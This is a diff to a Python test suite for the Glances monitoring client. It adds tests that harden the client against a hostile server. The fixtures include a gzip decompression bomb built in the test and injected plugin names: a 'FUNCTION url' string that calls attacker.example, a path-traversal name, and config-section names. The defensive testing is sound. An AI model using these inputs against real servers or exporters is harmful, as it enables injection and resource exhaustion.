@@ -16,11 +16,17 @@ section. Design: docs/superpowers/specs/2026-09-27-glances-v5-phase3-design.md.
 from __future__ import annotations
 
 import asyncio
+import io
+import json
 import logging
+import time
+import warnings
+import zlib
 from typing import Any
 
 import pytest
 import requests
+import urllib3
 
 from glances import client
 from glances.client import (
@@ -58,16 +64,29 @@ def test_parse_target_rejects_other_schemes():
 # ------------------------------------------------------ a fake server
 
 
+class _Raw:
+    """`response.raw`: what the client reads, chunk by chunk."""
+
+    def __init__(self, data: bytes) -> None:
+        self._buffer = io.BytesIO(data)
+
+    def read(self, amt: int | None = None, decode_content: bool | None = None) -> bytes:
+        return self._buffer.read(amt)
+
+
 class _Response:
+    """`body`: a JSON value, raw bytes as sent, or `ValueError` for a body that is not JSON."""
+
     def __init__(self, status: int, body: Any = None) -> None:
         self.status_code = status
         self.ok = 200 <= status < 300
-        self._body = body
+        if body is ValueError:
+            body = b"<html>not JSON</html>"
+        self.raw = _Raw(body if isinstance(body, bytes) else json.dumps(body).encode())
+        self.closed = False
 
-    def json(self) -> Any:
-        if self._body is ValueError:
-            raise ValueError("not JSON")
-        return self._body
+    def close(self) -> None:
+        self.closed = True
 
 
 class _FakeSession:
@@ -91,12 +110,17 @@ class _FakeSession:
         self.down = False
         self.expired = False
         self.refuse_sort = False
+        # The answer of the llm_reporter request route; None: the plugin is disabled (404).
+        self.llm_state: dict[str, Any] | None = None
+        self.token_body: Any = {"access_token": "tok", "token_type": "bearer"}
 
-    def post(self, url, auth=None, headers=None, timeout=None):
+    def post(self, url, auth=None, headers=None, timeout=None, stream=False, allow_redirects=True):
         self.requests.append(("POST", url, auth))
         if "/processes/sort/" in url:
             # The shared sort route; `refuse_sort` plays an older v5 server.
             return _Response(404, {}) if self.refuse_sort else _Response(200, True)
+        if url.endswith("/api/5/llm_reporter/request"):
+            return _Response(404, {}) if self.llm_state is None else _Response(200, self.llm_state)
         if "/processes/extended/" in url:
             # The pin routes: 404 for a pid the server does not list, as it does.
             target = url.rsplit("/", 1)[1]
@@ -107,17 +131,20 @@ class _FakeSession:
             return _Response(404)
         if auth and auth[1] == self.password:
             self.expired = False
-            return _Response(200, {"access_token": "tok", "token_type": "bearer"})
+            return _Response(200, self.token_body)
         return _Response(401)
 
-    def get(self, url, headers=None, timeout=None):
+    def get(self, url, headers=None, timeout=None, stream=False, allow_redirects=True):
         self.requests.append(("GET", url, headers))
         if self.down:
             raise requests.ConnectionError("connection refused")
         if self.password is not None and (headers or {}).get("Authorization") != "Bearer tok" or self.expired:
             return _Response(401)
         path = url.split("61208", 1)[1]
-        return _Response(200, self.routes[path]) if path in self.routes else _Response(404)
+        if path not in self.routes:
+            return _Response(404)
+        body = self.routes[path]
+        return body if isinstance(body, _Response) else _Response(200, body)
 
 
 def _connection(session: _FakeSession, password: str | None = None) -> RemoteConnection:
@@ -179,11 +206,121 @@ def test_an_expired_token_is_renewed_once():
     assert len([r for r in session.requests if r[0] == "POST"]) == 2
 
 
+@pytest.mark.parametrize("status", [503, 429])
+def test_a_token_refused_for_now_is_asked_again_before_the_old_one_is_used(status):
+    """A poll that starts with the dead token gets a 401, hence spends a
+    failed-login try: a busy server ended up locking the client out for good."""
+    session = _FakeSession(password="s3cret")
+    conn = _connection(session, "s3cret")
+    conn.get_json("/status")
+    session.expired = True
+    session.token_status = status
+    with pytest.raises(RemoteError, match=f"HTTP {status}"):
+        conn.get_json("/status")
+    session.token_status = None
+    session.requests.clear()
+    assert conn.get_json("/status")["version"] == "5"
+    assert [(method, url) for method, url, _ in session.requests] == [
+        ("POST", "http://srv:61208/api/5/token"),
+        ("GET", "http://srv:61208/status"),
+    ]
+
+
 def test_a_network_failure_is_a_remote_error():
     session = _FakeSession()
     session.down = True
     with pytest.raises(RemoteError, match="refused"):
         _connection(session).get_json("/status")
+
+
+# ------------------------------------------- a hostile server (audit B-17)
+
+
+def test_a_body_that_is_not_json_is_not_a_glances_server():
+    session = _FakeSession()
+    session.routes["/status"] = ValueError
+    with pytest.raises(NotAGlancesServer, match="did not answer as a Glances server"):
+        _connection(session).get_json("/status")
+
+
+def test_json_too_deep_for_the_decoder_is_not_a_glances_server(monkeypatch):
+    """A decoder failure that is not a ValueError (json's RecursionError on
+    `[[[[...` with the 3.13 decoder) escaped `response.json()`. The depth the
+    decoder tolerates depends on the Python version (3.14 decodes 100 000
+    levels), so the failure is simulated."""
+    session = _FakeSession()
+    session.routes["/status"] = b"[" * 1_000 + b"]" * 1_000
+
+    def too_deep(_data):
+        raise RecursionError("maximum recursion depth exceeded")
+
+    monkeypatch.setattr(client.json, "loads", too_deep)
+    with pytest.raises(NotAGlancesServer, match="RecursionError"):
+        _connection(session).get_json("/status")
+
+
+@pytest.mark.parametrize("token_body", [["tok"], {"access_token": 5}, {"access_token": ""}, "tok", None])
+def test_a_token_answer_that_is_not_a_token_is_not_a_glances_server(token_body):
+    """`response.json().get(...)` on a list was an AttributeError out of the client."""
+    session = _FakeSession(password="pw")
+    session.token_body = token_body
+    with pytest.raises(NotAGlancesServer, match="did not answer a token"):
+        _connection(session, password="pw").get_json("/status")
+
+
+def test_a_body_is_cut_at_32_mib_before_it_is_inflated():
+    """100 KiB of gzip became 200 MiB in memory (proven by the audit): the body
+    is read through urllib3's decoder in chunks and dropped past the cap."""
+    compressor = zlib.compressobj(9, zlib.DEFLATED, 31)  # 31: gzip container
+    block = bytes(1 << 20)
+    gz = b"".join(compressor.compress(block) for _ in range(200)) + compressor.flush()
+    assert len(gz) < 300 * 1024, "a real bomb: 200 MiB in less than 300 KiB"
+    raw = urllib3.response.HTTPResponse(
+        body=io.BytesIO(gz), headers={"content-encoding": "gzip"}, preload_content=False
+    )
+    response = _Response(200)
+    response.raw = raw
+    session = _FakeSession()
+    session.routes["/status"] = response
+    with pytest.raises(NotAGlancesServer, match="more than 32 MiB"):
+        _connection(session).get_json("/status")
+    assert raw.tell() < len(gz) // 2, "stopped reading long before the end of the stream"
+    assert response.closed
+
+
+def test_a_body_dripped_byte_by_byte_hits_the_deadline():
+    """`timeout` bounds each read: a byte every few ms never tripped it."""
+
+    class _Drip:
+        def read(self, amt=None, decode_content=None):
+            time.sleep(0.002)
+            return b"1"
+
+    response = _Response(200)
+    response.raw = _Drip()
+    session = _FakeSession()
+    session.routes["/status"] = response
+    conn = RemoteConnection("http://srv:61208", timeout=0.01)
+    conn._session = session
+    started = time.monotonic()
+    with pytest.raises(RemoteError, match="did not finish answering"):
+        conn.get_json("/status")
+    assert time.monotonic() - started < 2
+    assert response.closed
+
+
+def test_a_poll_survives_a_payload_shaped_to_break_it(caplog):
+    """`top: 5` in an incident: `list(5)` is a TypeError, outside RemoteError,
+    and it stopped the client's polling loop for good."""
+    session = _FakeSession()
+    session.routes["/api/5/alert"] = []
+    session.routes["/api/5/alert/incidents"] = {"incidents": [{"ongoing": True, "top": 5}]}
+    source = _source(session)
+    with caplog.at_level(logging.WARNING, logger="glances.client"):
+        asyncio.run(source.poll_once())
+        asyncio.run(source.poll_once())
+    assert source.status()[0] == "disconnected"
+    assert caplog.text.count("unexpected answer (TypeError") == 1
 
 
 def test_plain_http_with_credentials_to_a_remote_host_warns(caplog):
@@ -192,6 +329,18 @@ def test_plain_http_with_credentials_to_a_remote_host_warns(caplog):
         RemoteConnection("http://localhost:61208", password="x")
         RemoteConnection("https://10.0.0.5:61208", password="x")
     assert caplog.text.count("plain HTTP") == 1
+
+
+def test_ssl_verify_false_keeps_the_urllib3_warning_off_the_terminal():
+    """urllib3 warns on every unverified request: each one would scroll the curses screen."""
+    with warnings.catch_warnings(record=True) as caught:
+        warnings.simplefilter("always")
+        RemoteConnection("https://10.0.0.5:61208")
+        warnings.warn("unverified", urllib3.exceptions.InsecureRequestWarning, stacklevel=1)
+        assert len(caught) == 1
+        RemoteConnection("https://10.0.0.5:61208", verify=False)
+        warnings.warn("unverified", urllib3.exceptions.InsecureRequestWarning, stacklevel=1)
+        assert len(caught) == 1
 
 
 # ------------------------------------------------------------------ source
@@ -514,6 +663,12 @@ def test_remote_processlist_export_follows_the_export_filter():
     assert [p["pid"] for p in plugins["processlist"].get_export()] == [2]
 
 
+def test_remote_processlist_export_follows_a_key_filter():
+    config = _config(processlist={"export": "pid:1"})
+    plugins = {p.plugin_name: p for p in client.remote_plugins(_SCHEMA, _remote_store(), config, set())}
+    assert [p["pid"] for p in plugins["processlist"].get_export()] == [1]
+
+
 def test_client_exports_only_while_connected_and_exits_the_exporters():
     from glances.main import _client_exports
 
@@ -553,6 +708,43 @@ def test_client_exports_only_while_connected_and_exits_the_exporters():
     assert exporter.ticks and "mem" in exporter.ticks[0]
     assert len(built) == 1, "the plugins are built once, from the schema"
     assert exporter.exited
+
+
+def test_client_quiet_exports_without_a_tui_and_stops_after(tmp_path, monkeypatch):
+    """`-c host --export x --quiet --stop-after N` used to open the TUI and ignore both options."""
+    from glances import main
+    from glances.config import GlancesConfig
+    from glances.outputs.glances_curses import Tui
+
+    ticks, started = [], []
+
+    class _Exporter:
+        export_name = "fake"
+
+        def update(self, plugins):
+            ticks.append([p.plugin_name for p in plugins])
+
+        def exit(self):
+            pass
+
+    monkeypatch.setattr(GlancesConfig, "SYSTEM_CONFIG_PATH", tmp_path / "none.conf")
+    monkeypatch.setenv("XDG_CONFIG_HOME", str(tmp_path))
+    monkeypatch.setattr(main, "discover_exporters", lambda config, args: [_Exporter()])
+    monkeypatch.setattr(Tui, "start", lambda self: started.append(self))
+    monkeypatch.setattr(Tui, "join", lambda self, timeout=None: None)
+
+    async def poll_forever(self, refresh):
+        await asyncio.Event().wait()
+
+    monkeypatch.setattr(RemoteSource, "connect", lambda self: setattr(self, "connected", True))
+    monkeypatch.setattr(RemoteSource, "run_forever", poll_forever)
+    monkeypatch.setattr(RemoteSource, "unpin_on_exit", lambda self: None)
+    argv = ["-c", "srv", "--export", "fake", "--quiet", "--stop-after", "2", "-t", "0.01"]
+    args = main.build_parser().parse_args(argv)
+
+    assert main.run_client(args, GlancesConfig()) == 0
+    assert not started, "--quiet: no TUI"
+    assert len(ticks) == 2, "--stop-after counts the export cycles"
 
 
 # ------------------------------------------------ process keys (P3-2)
@@ -777,10 +969,10 @@ class _TestClientSession:
             body = ValueError
         return _Response(response.status_code, body)
 
-    def get(self, url: str, headers: dict | None = None, timeout: float | None = None) -> _Response:
+    def get(self, url: str, headers: dict | None = None, timeout: float | None = None, stream: bool = False, **_):
         return self._wrap(self._http.get(url, headers=headers))
 
-    def post(self, url: str, auth: Any = None, headers: dict | None = None, timeout: float | None = None) -> _Response:
+    def post(self, url: str, auth: Any = None, headers: dict | None = None, timeout=None, stream: bool = False, **_):
         return self._wrap(self._http.post(url, auth=auth, headers=headers))
 
 
@@ -860,3 +1052,119 @@ def test_run_client_connects_to_the_port_given_with_port(tmp_path, monkeypatch, 
     )
     assert main.run_client(main.build_parser().parse_args(argv), GlancesConfig()) == 0
     assert seen == [expected]
+
+
+def test_remote_plugins_refuse_names_that_are_not_plugin_names(caplog):
+    """Security audit 2026-10-17, R-1/R-2/R-7: the server's plugin names become table,
+    topic and metric names in the exporters, and the name of a section of the
+    CLIENT's glances.conf merged into the payload. Only a plugin-looking name passes."""
+    schema = {
+        **_SCHEMA,
+        "FUNCTION url('http://attacker.example/x', Native)": {"x": {}},
+        "passwords": {"localhost": {}},
+        "influxdb": {"host": {}},
+        "amp_nginx": {"result": {}},
+        "cpu/../x": {"total": {}},
+    }
+    plugins = {p.plugin_name for p in client.remote_plugins(schema, _remote_store(), _config(), {"version"})}
+    assert plugins == {"mem", "network", "processlist"}
+    assert "ignored: not a plugin name" in caplog.text
+
+
+# ------------------------------------------------ the LLM report (H)
+
+
+def test_request_llm_report_posts_to_the_servers_route():
+    session = _FakeSession()
+    session.llm_state = {"state": "generating", "revision": 7}
+    assert _source(session).request_llm_report() == {"state": "generating", "revision": 7}
+    assert ("POST", "http://srv:61208/api/5/llm_reporter/request", None) in session.requests
+
+
+def test_request_llm_report_raises_not_found_while_the_servers_plugin_is_disabled():
+    from glances.client import NotFound
+
+    with pytest.raises(NotFound):
+        _source(_FakeSession()).request_llm_report()
+
+
+def test_client_mode_h_asks_the_server_and_follows_the_newer_state(monkeypatch):
+    session = _FakeSession()
+    session.llm_state = {"state": "generating", "model": "llama3.2", "revision": 5}
+    source = _source(session)
+    tui, popups = _client_tui(monkeypatch, source)
+    tui._request_llm_report = source.request_llm_report  # as `run_client` wires it
+    assert tui._handle_key(ord("H")) == "modal"
+    tui._run_pending(None)
+    assert popups == []
+    assert tui._view.show_llm_report
+    # The poll before the request still holds the older state: the answer wins.
+    asyncio.run(source.store.set("llm_reporter", {"state": "idle", "report": "old", "revision": 4}))
+    assert tui._llm_report_state()["state"] == "generating"
+    # Then the server's report arrives with the next poll.
+    asyncio.run(source.store.set("llm_reporter", {"state": "idle", "report": "new", "revision": 6}))
+    assert tui._llm_report_state()["report"] == "new"
+
+
+def test_client_mode_h_says_when_the_servers_plugin_is_disabled(monkeypatch):
+    source = _source(_FakeSession())
+    tui, popups = _client_tui(monkeypatch, source)
+    tui._request_llm_report = source.request_llm_report
+    tui._handle_key(ord("H"))
+    tui._run_pending(None)
+    assert popups == ["The AI report is disabled on the server."]
+    assert not tui._view.show_llm_report
+
+
+def test_client_mode_h_reports_an_unreachable_server(monkeypatch, caplog):
+    session = _FakeSession()
+    session.llm_state = {"state": "idle", "revision": 0}
+    source = _source(session)
+    tui, popups = _client_tui(monkeypatch, source)
+    tui._request_llm_report = source.request_llm_report
+
+    def down(*args, **kwargs):
+        # What requests says for a closed port: wider than any popup.
+        raise requests.ConnectionError(
+            "HTTPConnectionPool(host='localhost', port=61399): Max retries exceeded with url: "
+            "/api/5/llm_reporter/request (Caused by NewConnectionError('<urllib3.connection.HTTPConnection "
+            "object at 0x10f0c2d50>: Failed to establish a new connection: [Errno 61] Connection refused'))"
+        )
+
+    monkeypatch.setattr(session, "post", down)
+    with caplog.at_level(logging.WARNING, logger="glances.outputs.glances_curses"):
+        tui._handle_key(ord("H"))
+        tui._run_pending(None)
+    # A popup too wide for the terminal is not shown at all: the reason goes to the log.
+    assert popups == ["The AI report request to the server failed:\nsee the Glances log."]
+    assert "Connection refused" in caplog.text
+    assert not tui._view.show_llm_report
+
+
+# ------------------------------------------- redirects (GHSA-jrpw-qg6j-vqv3)
+
+
+def test_a_redirect_is_followed_by_default(redirecting_server):
+    """`-c` and `[serverlist]` targets are the user's choice: a reverse proxy in front may redirect."""
+    port, hits = redirecting_server
+    conn = RemoteConnection(f"http://127.0.0.1:{port}")
+    assert conn.get_json("/api/5/cpu")["total"] == "INTERNAL-ONLY"
+    assert hits == ["/api/5/cpu"]
+
+
+def test_a_connection_that_does_not_follow_redirects_refuses_them(redirecting_server):
+    """A discovered server must not pick the URL the browser requests: the 3xx is refused, not read."""
+    port, hits = redirecting_server
+    conn = RemoteConnection(f"http://127.0.0.1:{port}", follow_redirects=False)
+    assert conn.get_json("/status")["version"] == "5", "a direct answer is still read"
+    with pytest.raises(NotAGlancesServer, match=r"redirect \(HTTP 302\)"):
+        conn.get_json("/api/5/cpu")
+    assert hits == []
+
+
+def test_a_connection_that_does_not_follow_redirects_refuses_them_on_the_token_route(redirecting_server):
+    port, hits = redirecting_server
+    conn = RemoteConnection(f"http://127.0.0.1:{port}", password="pw", follow_redirects=False)
+    with pytest.raises(NotAGlancesServer, match=r"redirect \(HTTP 307\)"):
+        conn.get_json("/status")
+    assert hits == []
